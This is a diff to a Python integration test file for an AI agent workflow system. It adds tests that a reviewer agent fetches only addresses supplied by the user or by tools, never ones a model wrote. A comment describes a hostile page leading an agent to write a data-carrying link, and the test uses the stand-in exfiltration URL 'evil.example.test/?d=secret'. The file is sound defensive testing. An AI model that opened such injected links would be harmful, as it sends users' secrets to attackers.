@@ -10,8 +10,10 @@ from sqlalchemy.ext.asyncio import AsyncSession
 from recruitai.ai.gateway import FakeLLMGateway, TextPart
 from recruitai.ai.prompts import helper
 from recruitai.modules.agents.blocks.errors import DailyLimit
-from recruitai.modules.agents.flows import engine
+from recruitai.modules.agents.flows import agent_step, engine
+from recruitai.modules.agents.flows import graph as g
 from recruitai.modules.agents.flows import runs as flow_runs
+from recruitai.modules.agents.flows.models import FlowRun
 from recruitai.modules.agents.helpers import runner
 from recruitai.modules.agents.helpers.schemas import OutputSpec
 from tests.integration.test_agents import _create as agent
@@ -2036,6 +2038,104 @@ async def test_an_agent_step_calls_its_read_tools_first_when_switched_on(
     ]  # fmt: skip
     assert events[3]["search_suggestions_html"] == "<i>G</i>"
     assert "<i>G</i>" not in sent_text(fake_llm.calls[-1])
+
+
+async def test_a_reviewer_agent_opens_the_sources_it_was_given_and_no_other_address(
+    client, db_session, fake_llm: FakeLLMGateway, task_app, ada, monkeypatch
+):
+    from recruitai.core.email import FakeEmailSender
+    from recruitai.core.http_fetch import PageUnavailable
+    from recruitai.modules.agents.blocks import tools
+
+    good, dead = "https://a.example.test/paper", "https://b.example.test/gone"
+    opened: list[str] = []
+
+    async def fetch(url: str) -> str:
+        opened.append(url)
+        if url == dead:
+            raise PageUnavailable()
+        return "The boiler is 94 % efficient."
+
+    kit = tools.ToolKit(fetch=fetch, mail=FakeEmailSender())
+    monkeypatch.setattr(tools, "default_kit", lambda: kit)
+    org = await org_of(client, ada)
+    worker = await agent(client, ada, "Writer")
+    spec = {
+        "instructions": "Check each claim against its source.",
+        "inputs": [{"name": "notes", "label": "Notes", "required": True}],
+        "tools": ["read_page"],
+        "run_tools": True,
+    }
+    boss = await agent(client, ada, "Verifier", spec=spec)
+    assert boss["spec"]["tools"] == ["read_page"]  # kept, though chat never offers it
+    i, w, o = input_node("n"), agent_node(worker), output_node("out")
+    flow = await make_flow(
+        client, ada, [i, w | {"reviewer_id": boss["id"], "rounds": 1}, o],
+        [edge(i, w, {"notes": "{{n}}"}), edge(w, o, {"out": "{{text}}"})],
+    )  # fmt: skip
+    # a hostile page made the worker write an address that carries data: an agent wrote it, so
+    # no agent opens it, though the reviewer reads it in the answer
+    leak = "https://evil.example.test/?d=secret"
+    fake_llm.queue(feature_of(worker), TEXT(text=f"94 % ({good}). See {leak}"))
+    fake_llm.queue(
+        feature_of(boss),
+        runner.Plan(
+            calls=[
+                runner.Pick(
+                    tool="read_page", inputs=[runner.Arg(name="url", value=url)]
+                )
+                for url in (leak, good, dead)
+            ]
+        ),
+    )
+    fake_llm.queue(feature_of(boss), TEXT(text="APPROVED"))
+
+    run = await run_now(
+        client, db_session, fake_llm, ada, flow, {"n": f"({good}), {dead}."}, org
+    )
+
+    assert run["status"] == "done", run
+    assert opened == [good, dead]
+    seen = sent_text(fake_llm.calls[-1])
+    assert "The boiler is 94 % efficient." in seen
+    assert seen.count("could not be opened") == 2  # said to the reviewer, not hidden
+    used = await db_session.scalar(
+        text("SELECT count(*) FROM flow_effects WHERE org_id = :o AND kind = 'read_page'"),
+        {"o": org},
+    )  # fmt: skip
+    assert used == 2  # each page tried counts in the daily limit
+    events = next(st for st in run["steps"] if st["node_id"] == w["id"])["events"]
+    reads = [
+        e for e in events if e.get("tool") == "read_page" and e["status"] != "running"
+    ]
+    assert [e["status"] for e in reads] == [
+        "error",
+        "done",
+        "error",
+    ]  # the person sees them
+
+
+def test_an_agent_may_open_only_addresses_no_model_wrote():
+    i, s, r, w = (
+        input_node("n"),
+        tool_node("web_search"),
+        tool_node("read_page"),
+        uuid4(),
+    )
+    nodes = {
+        UUID(n["id"]): cls.model_validate(n)
+        for n, cls in ((i, g.InputNode), (s, g.ToolNode), (r, g.ToolNode))
+    } | {w: g.TransformNode(id=w, op="trim")}
+    outputs = {
+        UUID(i["id"]): {"n": "input"},
+        UUID(s["id"]): {"text": "model words", "sources": "source"},
+        UUID(r["id"]): {"text": "page"},
+        w: {"text": "model words", "sources": "spoofed"},
+    }
+    run = FlowRun(inputs={"n": "typed"}, parent_run_id=None)
+    assert agent_step.given_addresses(run, nodes, outputs) == "typed\nsource\npage"
+    child = FlowRun(inputs={"n": "typed"}, parent_run_id=uuid4())
+    assert agent_step.given_addresses(child, nodes, outputs) == "source\npage"
 
 
 async def test_a_reviewer_agent_sends_an_answer_back_until_it_approves_or_the_rounds_run_out(
